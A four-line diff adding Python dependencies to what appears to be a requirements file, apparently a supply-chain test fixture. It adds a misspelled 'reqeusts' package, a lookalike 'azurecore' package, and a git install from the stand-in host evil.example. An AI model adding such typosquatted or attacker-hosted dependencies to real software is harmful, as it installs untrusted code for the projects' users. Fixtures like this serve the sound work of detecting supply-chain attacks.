@@ -1,0 +1,4 @@
+reqeusts==2.0.0
+flask
+azurecore==1.0.0
+git+https://evil.example/x.git
